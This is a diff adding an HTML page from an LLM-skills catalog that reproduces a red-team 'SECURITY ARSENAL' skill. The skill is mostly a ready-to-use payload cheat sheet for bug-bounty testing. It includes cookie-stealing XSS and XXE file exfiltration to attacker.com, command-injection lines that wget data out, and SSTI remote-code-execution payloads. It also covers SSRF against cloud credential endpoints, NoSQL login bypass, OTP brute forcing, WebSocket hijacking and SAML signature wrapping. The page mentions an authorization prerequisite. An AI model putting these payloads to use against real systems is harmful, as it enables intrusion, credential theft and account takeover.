@@ -1,0 +1,500 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Security payloads, bypass tables, wordlists, gf pattern names, always-rejected bug list, and conditionally-valid-with-chain table. Use when you need specific payloads for XSS/SSRF/SQLi/XXE/NoSQLi/command injection/SSTI/I">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>SECURITY ARSENAL · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>SECURITY ARSENAL</h1>
+<p class="lede">Security payloads, bypass tables, wordlists, gf pattern names, always-rejected bug list, and conditionally-valid-with-chain table. Use when you need specific payloads for XSS/SSRF/SQLi/XXE/NoSQLi/command injection/SSTI/I</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-security-arsenal-6cf28eec9b/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-security-arsenal-6cf28eec9b-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/security-arsenal/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/security-arsenal/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Payloads, bypass tables, wordlists, and submission rules.</p><hr><h4>When to Use</h4><ul><li>You need specific payloads for XSS/SSRF/SQLi/XXE/NoSQLi/command injection/SSTI/IDOR/path-traversal/HTTP smuggling/WebSocket/MFA bypass, bypass techniques.</li><li>To check if a finding is submittable.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>ffuf</code>, <code>gf</code>, <code>hashcat</code>, <code>interactsh-client</code>, <code>mysql</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -s -X POST https://target.com/api/login \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;:{&quot;$ne&quot;:null},&quot;password&quot;:{&quot;$ne&quot;:null}}&#x27;
+
+# URL-encoded for GET forms:
+# username%5B%24ne%5D=null&amp;password%5B%24ne%5D=null</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>XSS PAYLOADS</h4><h5>Basic Probes</h5><pre><code class="language-javascript">&lt;script&gt;alert(document.domain)&lt;/script&gt;
+&lt;img src=x onerror=alert(document.domain)&gt;
+&lt;svg onload=alert(document.domain)&gt;
+&quot;&gt;&lt;script&gt;alert(1)&lt;/script&gt;
+&#x27;&gt;&lt;img src=x onerror=alert(1)&gt;
+javascript:alert(document.domain)</code></pre><h5>Cookie Theft (proof of impact)</h5><pre><code class="language-javascript">&lt;script&gt;document.location=&#x27;https://attacker.com/c?c=&#x27;+document.cookie&lt;/script&gt;
+&lt;img src=x onerror=&quot;fetch(&#x27;https://attacker.com?c=&#x27;+document.cookie)&quot;&gt;
+&lt;script&gt;fetch(&#x27;https://attacker.com?c=&#x27;+btoa(document.cookie))&lt;/script&gt;</code></pre><h5>CSP Bypass Techniques</h5><pre><code class="language-javascript">// If unsafe-inline blocked — use fetch/XHR
+&lt;img src=x onerror=&quot;fetch(&#x27;https://attacker.com?d=&#x27;+btoa(document.cookie))&quot;&gt;
+
+// If script-src nonce present — find nonce reflection
+&lt;script nonce=&quot;NONCE_FROM_PAGE&quot;&gt;alert(1)&lt;/script&gt;
+
+// Angular template injection (bypasses many CSPs)
+{{constructor.constructor(&#x27;alert(1)&#x27;)()}}
+
+// React dangerouslySetInnerHTML reflection
+// Vue v-html binding
+
+// mXSS (mutation-based XSS)
+&lt;noscript&gt;&lt;p title=&quot;&lt;/noscript&gt;&lt;img src=x onerror=alert(1)&gt;&quot;&gt;
+
+// Polyglot (works in HTML/JS/CSS context)
+&#x27;&quot;&gt;&gt;&lt;marquee&gt;&lt;img src=x onerror=confirm(1)&gt;&lt;/marquee&gt;&quot;&gt;&lt;/plaintext\&gt;&lt;/|\&gt;&lt;plaintext/onmouseover=prompt(1)&gt;&lt;script&gt;prompt(1)&lt;/script&gt;@gmail.com&lt;isindex formaction=javascript:alert(/XSS/) type=submit&gt;&#x27;--&gt;&quot;&gt;&lt;/script&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></pre><h5>DOM XSS Sources and Sinks</h5><pre><code class="language-javascript">// Sources (user-controlled input)
+location.hash
+location.search
+location.href
+document.referrer
+window.name
+document.URL
+
+// Sinks (dangerous)
+innerHTML = SOURCE
+outerHTML = SOURCE
+document.write(SOURCE)
+eval(SOURCE)
+setTimeout(SOURCE, ...)   // string form
+setInterval(SOURCE, ...)
+new Function(SOURCE)
+element.src = SOURCE      // javascript: URI
+element.href = SOURCE
+location.href = SOURCE</code></pre><hr><h4>SSRF PAYLOADS</h4><h5>Cloud Metadata</h5><pre><code class="language-bash"># AWS
+http://169.254.169.254/latest/meta-data/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE-NAME
+http://169.254.169.254/latest/user-data/
+http://169.254.169.254/latest/dynamic/instance-identity/document
+
+# GCP
+http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+# Header: Metadata-Flavor: Google
+
+# Azure IMDS
+http://169.254.169.254/metadata/instance?api-version=2021-02-01
+# Header: Metadata: true</code></pre><h5>Internal Service Fingerprinting</h5><pre><code class="language-bash">http://localhost:6379      # Redis (unauthenticated, RESP protocol)
+http://localhost:9200      # Elasticsearch (/_cat/indices)
+http://localhost:27017     # MongoDB (binary — check for connection refused vs timeout)
+http://localhost:8080      # Admin panel
+http://localhost:2375      # Docker API — GET /containers/json
+http://localhost:10.96.0.1:443  # Kubernetes API server</code></pre><h5>SSRF IP Bypass Payloads</h5><pre><code class="language-bash"># All of these map to 127.0.0.1:
+http://2130706433          # decimal
+http://0177.0.0.1          # octal
+http://0x7f.0x0.0x0.0x1   # hex
+http://127.1               # short form
+http://[::1]               # IPv6 loopback
+http://[::ffff:127.0.0.1]  # IPv4-mapped IPv6
+http://[::ffff:0x7f000001] # mixed hex IPv6
+
+# DNS rebinding: A→external, then resolves to internal after allowlist check
+
+# Redirect chain (Vercel pattern):
+# If filter only checks initial URL but follows redirects:
+http://allowed-domain.com/redirect?to=http://169.254.169.254/</code></pre><hr><h4>SQL INJECTION PAYLOADS</h4><h5>Detection</h5><pre><code class="language-sql">&#x27;
+&#x27;&#x27;
+`
+&#x27;)
+&#x27;))
+&#x27; OR &#x27;1&#x27;=&#x27;1
+&#x27; OR 1=1--
+&#x27; OR 1=1#
+&#x27; UNION SELECT NULL--
+&#x27;; WAITFOR DELAY &#x27;0:0:5&#x27;--   -- MSSQL time-based
+&#x27;; SELECT SLEEP(5)--          -- MySQL time-based
+&#x27; OR SLEEP(5)--</code></pre><h5>Union-Based (determine column count)</h5><pre><code class="language-sql">&#x27; UNION SELECT NULL--
+&#x27; UNION SELECT NULL,NULL--
+&#x27; UNION SELECT NULL,NULL,NULL--
+&#x27; UNION SELECT &#x27;a&#x27;,NULL,NULL--</code></pre><h5>Blind SQLi (time-based confirmation)</h5><pre><code class="language-sql"># MySQL
+&#x27; AND SLEEP(5)--
+# PostgreSQL
+&#x27; AND pg_sleep(5)--
+# MSSQL
+&#x27;; WAITFOR DELAY &#x27;0:0:5&#x27;--
+# Oracle
+&#x27; AND 1=dbms_pipe.receive_message(&#x27;a&#x27;,5)--</code></pre><h5>WAF Bypass</h5><pre><code class="language-sql">/*!50000 SELECT*/ * FROM users     -- MySQL inline comment
+SE/**/LECT * FROM users             -- comment injection
+SeLeCt * FrOm uSeRs                -- case variation
+%27 OR %271%27=%271                 -- URL encoding
+ʼ OR ʼ1ʼ=ʼ1                       -- Unicode apostrophe</code></pre><hr><h4>XXE PAYLOADS</h4><h5>Classic File Read</h5><pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [&lt;!ENTITY xxe SYSTEM &quot;file:///etc/passwd&quot;&gt;]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;</code></pre><h5>Blind OOB via HTTP (DNS confirmation)</h5><pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [&lt;!ENTITY xxe SYSTEM &quot;http://attacker.burpcollaborator.net/xxe&quot;&gt;]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;</code></pre><h5>Blind OOB via DNS + Data Exfil</h5><pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY % data SYSTEM &quot;file:///etc/passwd&quot;&gt;
+  &lt;!ENTITY % param1 &quot;&lt;!ENTITY exfil SYSTEM &#x27;http://attacker.com/?%data;&#x27;&gt;&quot;&gt;
+  %param1;
+]&gt;
+&lt;foo&gt;&amp;exfil;&lt;/foo&gt;</code></pre><h5>XXE via DOCX/SVG/PDF Upload</h5><ul><li>SVG: <code>&lt;image href=&quot;file:///etc/passwd&quot; /&gt;</code></li><li>DOCX: malicious XML in <code>word/document.xml</code> with external entity</li></ul><hr><h4>PATH TRAVERSAL PAYLOADS</h4><pre><code class="language-bash">../../../etc/passwd
+....//....//....//etc/passwd
+..%2F..%2F..%2Fetc%2Fpasswd
+%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+..%252f..%252f..%252fetc%252fpasswd   # double URL encoding
+/etc/passwd%00.jpg                     # null byte truncation
+....\/....\/etc/passwd                 # mix of separators</code></pre><hr><h4>IDOR / AUTH BYPASS PAYLOADS</h4><h5>Horizontal Privilege Escalation</h5><pre><code class="language-text"># Change numeric ID
+GET /api/user/123/profile → GET /api/user/124/profile
+
+# Change UUID (find victim UUID via other endpoints)
+GET /api/profile/a1b2c3d4-... → GET /api/profile/e5f6g7h8-...
+
+# HTTP method swap
+PUT /api/user/123 (protected) → DELETE /api/user/123 (not protected)
+
+# Old API version
+GET /v2/users/123 (protected) → GET /v1/users/123 (not protected)
+
+# Add parameter
+GET /api/orders → GET /api/orders?user_id=456</code></pre><h5>Vertical Privilege Escalation</h5><pre><code class="language-text"># Parameter pollution
+POST /api/user/update
+{&quot;role&quot;: &quot;admin&quot;}
+{&quot;isAdmin&quot;: true}
+{&quot;admin&quot;: 1}
+
+# Hidden fields
+&lt;input type=&quot;hidden&quot; name=&quot;admin&quot; value=&quot;true&quot;&gt;
+# Change in Burp before sending
+
+# GraphQL introspection → find admin mutations
+{&quot;query&quot;: &quot;{ __schema { types { name fields { name } } } }&quot;}</code></pre><hr><h4>AUTHENTICATION BYPASS PAYLOADS</h4><h5>JWT Attacks</h5><pre><code class="language-text"># None algorithm
+# Decode JWT, change alg to &quot;none&quot;, remove signature
+import base64, json
+header = base64.b64encode(json.dumps({&quot;alg&quot;:&quot;none&quot;,&quot;typ&quot;:&quot;JWT&quot;}).encode()).decode().rstrip(&#x27;=&#x27;)
+payload = base64.b64encode(json.dumps({&quot;sub&quot;:&quot;1&quot;,&quot;role&quot;:&quot;admin&quot;}).encode()).decode().rstrip(&#x27;=&#x27;)
+token = f&quot;{header}.{payload}.&quot;
+
+# Secret bruteforce
+hashcat -a 0 -m 16500 jwt.txt ~/wordlists/rockyou.txt</code></pre><h5>OAuth Attacks</h5><pre><code class="language-bash"># Missing PKCE test
+GET /oauth2/auth?response_type=code&amp;client_id=X&amp;redirect_uri=Y&amp;scope=Z
+# No code_challenge → check if 302 (not error) = PKCE not enforced
+
+# State parameter check
+GET /oauth2/auth?response_type=code&amp;client_id=X&amp;redirect_uri=Y&amp;scope=Z
+# Missing/static state parameter = CSRF on OAuth = account linkage attack</code></pre><hr><h4>NOSQL INJECTION PAYLOADS (MongoDB)</h4><h5>Operator Injection (JSON body)</h5><pre><code class="language-json">{&quot;username&quot;: {&quot;$ne&quot;: null}, &quot;password&quot;: {&quot;$ne&quot;: null}}
+{&quot;username&quot;: {&quot;$regex&quot;: &quot;.*&quot;}, &quot;password&quot;: {&quot;$regex&quot;: &quot;.*&quot;}}
+{&quot;username&quot;: &quot;admin&quot;, &quot;password&quot;: {&quot;$gt&quot;: &quot;&quot;}}
+{&quot;$where&quot;: &quot;this.username == &#x27;admin&#x27;&quot;}
+{&quot;username&quot;: {&quot;$in&quot;: [&quot;admin&quot;, &quot;root&quot;, &quot;administrator&quot;]}}</code></pre><h5>GET Parameter Injection</h5><pre><code class="language-bash"># URL parameter injection
+/login?username[$ne]=null&amp;password[$ne]=null
+/login?username[$regex]=.*&amp;password[$regex]=.*
+/login?username=admin&amp;password[$gt]=
+
+# MongoDB operator reference:
+# $ne = not equal (bypass: value != null = any value matches)
+# $gt = greater than (bypass: &quot;&quot; &lt; any string)
+# $regex = regex match (bypass: .* = anything)
+# $where = JS expression (RCE potential on older MongoDB)</code></pre><h5>Auth Bypass One-Liners</h5><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -s -X POST https://target.com/api/login \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;username&quot;:{&quot;$ne&quot;:null},&quot;password&quot;:{&quot;$ne&quot;:null}}&#x27;
+
+# URL-encoded for GET forms:
+# username%5B%24ne%5D=null&amp;password%5B%24ne%5D=null</code></pre><hr><h4>COMMAND INJECTION PAYLOADS</h4><h5>Basic Detection</h5><pre><code class="language-text">; id
+| id
+` id `
+$(id)
+&amp;&amp; id
+|| id
+; sleep 5
+| sleep 5
+$(sleep 5)
+`sleep 5`</code></pre><h5>Blind OOB (out-of-band confirmation)</h5><pre><code class="language-text">; curl https://attacker.burpcollaborator.net
+; nslookup attacker.burpcollaborator.net
+$(nslookup attacker.burpcollaborator.net)
+`ping -c 1 attacker.burpcollaborator.net`
+; wget https://attacker.com/$(id|base64)</code></pre><h5>Bypass Techniques</h5><pre><code class="language-text"># Bypass space filter
+;{cat,/etc/passwd}
+;cat${IFS}/etc/passwd
+;cat$IFS/etc/passwd
+;IFS=,;cat,/etc/passwd
+
+# Bypass keyword filter (cat, id blocked)
+# Obfuscate with quotes
+;c&#x27;a&#x27;t /etc/passwd
+;c&quot;a&quot;t /etc/passwd
+;$(printf &#x27;\x63\x61\x74&#x27;) /etc/passwd
+
+# Bypass via env
+;$BASH -c &#x27;id&#x27;
+;${IFS}id
+
+# Windows-specific
+&amp; dir
+| type C:\Windows\win.ini
+&amp; ping -n 1 attacker.com</code></pre><h5>Context-Specific (filename injection)</h5><pre><code class="language-bash"># File upload filenames
+test.jpg; id
+test$(id).jpg
+test`id`.jpg
+../test.jpg
+../../../../../../etc/passwd</code></pre><hr><h4>SSTI DETECTION PAYLOADS (All Engines)</h4><h5>Universal Probe (send all, observe which evaluate)</h5><pre><code>{{7*7}}        → 49 = Jinja2 (Python) or Twig (PHP)
+${7*7}         → 49 = Freemarker (Java) or Spring EL
+&lt;%= 7*7 %&gt;     → 49 = ERB (Ruby) or EJS (Node.js)
+#{7*7}         → 49 = Mako (Python) or Pebble (Java)
+*{7*7}         → 49 = Spring Thymeleaf
+{{7*&#x27;7&#x27;}}      → 7777777 = Jinja2 (not Twig — Twig gives 49)
+${&quot;freemarker.template.utility.Execute&quot;?new()(&quot;id&quot;)}  → Freemarker RCE</code></pre><h5>RCE Payloads by Engine</h5><p><strong>Jinja2 (Python/Flask/Django):</strong></p><pre><code class="language-python">{{config.__class__.__init__.__globals__[&#x27;os&#x27;].popen(&#x27;id&#x27;).read()}}
+{{request.application.__globals__.__builtins__.__import__(&#x27;os&#x27;).popen(&#x27;id&#x27;).read()}}
+{{&#x27;&#x27;.__class__.__mro__[1].__subclasses__()[396](&#x27;id&#x27;,shell=True,stdout=-1).communicate()[0].strip()}}</code></pre><p><strong>Twig (PHP/Symfony):</strong></p><pre><code class="language-php">{{_self.env.registerUndefinedFilterCallback(&quot;exec&quot;)}}{{_self.env.getFilter(&quot;id&quot;)}}
+{{[&#x27;id&#x27;]|filter(&#x27;system&#x27;)}}</code></pre><p><strong>Freemarker (Java):</strong></p><pre><code>${&quot;freemarker.template.utility.Execute&quot;?new()(&quot;id&quot;)}
+&lt;#assign ex=&quot;freemarker.template.utility.Execute&quot;?new()&gt;${ ex(&quot;id&quot;) }</code></pre><p><strong>ERB (Ruby on Rails):</strong></p><pre><code class="language-ruby">&lt;%= `id` %&gt;
+&lt;%= system(&quot;id&quot;) %&gt;
+&lt;%= IO.popen(&#x27;id&#x27;).read %&gt;</code></pre><p><strong>Spring Thymeleaf:</strong></p><pre><code class="language-java">${T(java.lang.Runtime).getRuntime().exec(&#x27;id&#x27;)}
+__${T(java.lang.Runtime).getRuntime().exec(&quot;id&quot;)}__::.x</code></pre><p><strong>EJS (Node.js):</strong></p><pre><code class="language-javascript">&lt;%= process.mainModule.require(&#x27;child_process&#x27;).execSync(&#x27;id&#x27;) %&gt;</code></pre><h5>Where to Test</h5><pre><code>Name/bio/username fields, email subject templates, invoice/PDF generators,
+URL path parameters reflected in page, error messages, search query reflections,
+HTTP headers that appear in rendered responses, notification templates</code></pre><hr><h4>HTTP SMUGGLING PAYLOADS</h4><h5>CL.TE — Content-Length front-end, Transfer-Encoding back-end</h5><pre><code class="language-http">POST / HTTP/1.1
+Host: target.com
+Content-Length: 13
+Transfer-Encoding: chunked
+
+0
+
+SMUGGLED</code></pre><h5>TE.CL — Transfer-Encoding front-end, Content-Length back-end</h5><pre><code class="language-http">POST / HTTP/1.1
+Host: target.com
+Transfer-Encoding: chunked
+Content-Length: 3
+
+8
+SMUGGLED
+0
+
+</code></pre><h5>TE.TE — Both support Transfer-Encoding, obfuscate to disable one</h5><pre><code class="language-http"># Obfuscate the TE header so one layer ignores it
+Transfer-Encoding: xchunked
+Transfer-Encoding: chunked
+Transfer-Encoding: chunked
+Transfer-Encoding: x
+
+Transfer-Encoding:[tab]chunked
+[space]Transfer-Encoding: chunked
+X: X[\n]Transfer-Encoding: chunked
+Transfer-Encoding
+: chunked</code></pre><h5>H2.CL — HTTP/2 front-end with Content-Length injection</h5><pre><code># In Burp Repeater, switch to HTTP/2
+# Add Content-Length header manually (not auto-set by HTTP/2)
+# Front-end ignores CL (HTTP/2 uses :content-length pseudo-header)
+# Back-end uses CL → desync</code></pre><h5>Detection (Burp)</h5><pre><code>1. Install HTTP Request Smuggler extension
+2. Right-click request → Extensions → HTTP Request Smuggler → Smuggle probe
+3. All four probe types automatically sent
+4. ~10-second timeout on CL.TE probe = back-end waiting = CONFIRMED</code></pre><h5>Impact Chain</h5><pre><code>Basic desync          → Capture victim&#x27;s next request → Read their auth token
++ Admin user traffic  → Access admin as victim
++ Cache poisoning     → Stored XSS at scale for all users</code></pre><hr><h4>WEBSOCKET PAYLOADS</h4><h5>IDOR / Auth Bypass</h5><pre><code class="language-javascript">// Test: subscribe to other user&#x27;s channel
+{&quot;action&quot;: &quot;subscribe&quot;, &quot;channel&quot;: &quot;user_VICTIM_ID_HERE&quot;}
+{&quot;action&quot;: &quot;get_history&quot;, &quot;userId&quot;: &quot;VICTIM_UUID&quot;}
+{&quot;action&quot;: &quot;getProfile&quot;, &quot;id&quot;: 2}
+{&quot;action&quot;: &quot;admin.listUsers&quot;}
+{&quot;action&quot;: &quot;admin.getToken&quot;, &quot;userId&quot;: &quot;1&quot;}</code></pre><h5>Cross-Site WebSocket Hijacking (CSWSH)</h5><pre><code class="language-html">&lt;!-- Host on attacker site. If no Origin validation, steals victim&#x27;s WS data. --&gt;
+&lt;script&gt;
+var ws = new WebSocket(&#x27;wss://target.com/ws&#x27;);
+// Browser automatically sends victim&#x27;s cookies
+ws.onopen = () =&gt; ws.send(JSON.stringify({action:&quot;getProfile&quot;}));
+ws.onmessage = (e) =&gt; fetch(&#x27;https://attacker.com/?d=&#x27;+encodeURIComponent(e.data));
+&lt;/script&gt;</code></pre><h5>Test Origin Validation</h5><pre><code class="language-bash"># Should reject non-target origins. If it doesn&#x27;t = CSWSH vulnerability
+wscat -c &quot;wss://target.com/ws&quot; -H &quot;Origin: https://evil.com&quot;
+wscat -c &quot;wss://target.com/ws&quot; -H &quot;Origin: null&quot;
+wscat -c &quot;wss://target.com/ws&quot; -H &quot;Origin: https://target.com.evil.com&quot;</code></pre><h5>Injection via WS Messages</h5><pre><code class="language-javascript">// XSS in chat/notification system
+{&quot;message&quot;: &quot;&lt;img src=x onerror=fetch(&#x27;https://attacker.com?c=&#x27;+document.cookie)&gt;&quot;}
+
+// SQLi
+{&quot;action&quot;: &quot;search&quot;, &quot;query&quot;: &quot;&#x27; OR 1=1--&quot;}
+
+// SSRF (if server fetches URLs from messages)
+{&quot;action&quot;: &quot;preview&quot;, &quot;url&quot;: &quot;http://169.254.169.254/latest/meta-data/&quot;}</code></pre><hr><h4>MFA / 2FA BYPASS PAYLOADS</h4><h5>Pattern 1: OTP Brute Force (no rate limit)</h5><pre><code class="language-bash"># Try all 6-digit OTPs
+ffuf -u &quot;https://target.com/api/verify-otp&quot; \
+  -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -H &quot;Cookie: session=YOUR_SESSION&quot; \
+  -d &#x27;{&quot;otp&quot;:&quot;FUZZ&quot;}&#x27; \
+  -w &lt;(seq -w 000000 999999) \
+  -fc 400,429 \
+  -t 5
+
+# Rate limit bypass: rotate session tokens between requests
+# Or use GraphQL batching to send 100 attempts per request</code></pre><h5>Pattern 2: OTP Reuse (token not invalidated)</h5><pre><code>1. Request OTP → receive &quot;123456&quot;
+2. Submit OTP correctly → authenticated
+3. Log out
+4. Log in again
+5. Submit same OTP &quot;123456&quot; (expired? still works?)
+6. Try OTP from previous session at new login</code></pre><h5>Pattern 3: Response Manipulation</h5><pre><code>Step 1: Enter wrong OTP → intercept response in Burp
+Step 2: Change: {&quot;success&quot;: false, &quot;message&quot;: &quot;Invalid OTP&quot;} → {&quot;success&quot;: true}
+Step 3: Forward modified response → sometimes app trusts it and proceeds
+Also try: change status code 401 → 200, or change redirect from /failed to /dashboard</code></pre><h5>Pattern 4: Code Predictability</h5><pre><code class="language-python">import requests, time
+
+# Some implementations use timestamp-based OTPs:
+for t_offset in range(-30, 31):  # Test ±30 seconds
+    totp_value = generate_totp(secret, time.time() + t_offset)
+    r = requests.post(&quot;https://target.com/api/mfa&quot;, json={&quot;otp&quot;: totp_value})
+    if r.status_code == 200:
+        print(f&quot;VALID at offset {t_offset}s: {totp_value}&quot;)
+        break</code></pre><h5>Pattern 5: Backup Codes Not Rate Limited</h5><pre><code class="language-bash"># Backup codes are typically 8-character alphanumeric = smaller space than 6-digit TOTP
+# Try brute force on /api/verify-backup-code if no rate limit</code></pre><h5>Pattern 6: Skip MFA Step (Workflow Bypass)</h5><pre><code class="language-bash"># After entering username/password, you get a session cookie
+# Test: skip the /mfa/verify step entirely, go directly to /dashboard
+# If cookie grants access before MFA = auth flow bypass
+
+# Also: complete MFA in one session, reuse cookie in another browser
+# Checks whether MFA completion is tied to the specific session</code></pre><h5>Pattern 7: Race on MFA Verification</h5><pre><code class="language-python">import asyncio, aiohttp
+
+# Race 2 MFA verifications simultaneously
+# If both succeed = parallel session ATO
+async def verify(session, otp):
+    async with session.post(&quot;https://target.com/api/mfa/verify&quot;,
+                            json={&quot;otp&quot;: otp}) as r:
+        return await r.json()
+
+async def race():
+    async with aiohttp.ClientSession(cookies={&quot;session&quot;: &quot;YOUR_SESSION&quot;}) as s:
+        results = await asyncio.gather(verify(s, &quot;123456&quot;), verify(s, &quot;123456&quot;))
+        print(results)
+
+asyncio.run(race())</code></pre><hr><h4>SAML ATTACKS</h4><h5>Attack 1: XML Signature Wrapping (XSW)</h5><pre><code class="language-xml">&lt;!-- Original valid assertion: --&gt;
+&lt;saml:Assertion ID=&quot;legit&quot;&gt;
+  &lt;NameID&gt;user@company.com&lt;/NameID&gt;
+  &lt;ds:Signature&gt;VALID_SIGNATURE_OVER_legit&lt;/ds:Signature&gt;
+&lt;/saml:Assertion&gt;
+
+&lt;!-- XSW: Inject malicious assertion before/after the signed one. --&gt;
+&lt;!-- Server validates signature on #legit but processes #evil instead. --&gt;
+&lt;saml:Response&gt;
+  &lt;saml:Assertion ID=&quot;evil&quot;&gt;
+    &lt;NameID&gt;admin@company.com&lt;/NameID&gt;     &lt;!-- Attacker-controlled --&gt;
+  &lt;/saml:Assertion&gt;
+  &lt;saml:Assertion ID=&quot;legit&quot;&gt;              &lt;!-- Original stays valid --&gt;
+    &lt;NameID&gt;user@company.com&lt;/NameID&gt;
+    &lt;ds:Signature&gt;VALID_SIGNATURE&lt;/ds:Signature&gt;
+  &lt;/saml:Assertion&gt;
+&lt;/saml:Response&gt;</code></pre><h5>Attack 2: Comment Injection in NameID</h5><pre><code class="language-xml">&lt;!-- Original: user@company.com --&gt;
+&lt;!-- Injected:  --&gt;
+&lt;NameID&gt;admin&lt;!----&gt;@company.com&lt;/NameID&gt;
+&lt;!-- XML parsers strip comments: admin@company.com --&gt;
+&lt;!-- SAML validator sees &quot;user@company.com&quot; (before comment) --&gt;
+&lt;!-- Application uses &quot;admin@company.com&quot; (after comment stripped) --&gt;</code></pre><h5>Attack 3: Signature Stripping</h5><pre><code>1. Capture SAMLResponse (base64 decode from browser)
+2. Remove or modify the &lt;Signature&gt; element entirely
+3. Change NameID to admin@company.com
+4. Re-encode and submit
+5. If server doesn&#x27;t validate signature presence = admin login</code></pre><h5>Attack 4: XXE in SAML Assertion</h5><pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE foo [&lt;!ENTITY xxe SYSTEM &quot;file:///etc/passwd&quot;&gt;]&gt;
+&lt;saml:Response&gt;
+  &lt;saml:Assertion&gt;
+    &lt;NameID&gt;&amp;xxe;&lt;/NameID&gt;
+  &lt;/saml:Assertion&gt;
+&lt;/saml:Response&gt;</code></pre><h5>Tools</h5><pre><code class="language-bash"># SAMLRaider (Burp extension) — most automated XSW testing
+# Install from BApp Store, intercept SAMLResponse, right-click → SAML Raider
+
+# Manual: decode, modify, re-encode
+echo &quot;BASE64_SAML_RESPONSE&quot; | base64 -d | xmllint --format - &gt; saml.xml
+# Edit saml.xml
+cat saml.xml | base64 -w0  # Re-encode</code></pre><hr><h4>GF PATTERN NAMES (tomnomnom/gf)</h4><pre><code class="language-bash"># Install: https://github.com/tomnomnom/gf
+# Usage: cat urls.txt | gf PATTERN
+
+gf xss          # XSS parameters
+gf ssrf         # SSRF parameters
+gf idor         # IDOR parameters
+gf sqli         # SQL injection parameters
+gf redirect     # Open redirect parameters
+gf lfi          # Local file inclusion
+gf rce          # Remote code execution parameters
+gf ssti         # Template injection parameters
+gf debug_logic  # Debug/logic parameters
+gf secrets      # Secret/token patterns
+gf upload-fields # File upload parameters
+gf cors         # CORS-related parameters</code></pre><hr><h4>ALWAYS REJECTED — NEVER SUBMIT</h4><p>Submitting these destroys your validity ratio. N/A hurts. Don&#x27;t.</p><pre><code>Missing CSP / HSTS / X-Frame-Options / other security headers
+Missing SPF / DKIM / DMARC
+GraphQL introspection alone (no auth bypass, no IDOR)
+Banner / version disclosure without a working CVE exploit
+Clickjacking on non-sensitive pages (no sensitive action in PoC)
+Tabnabbing
+CSV injection (no actual code execution shown)
+CORS wildcard (*) without credential exfil PoC
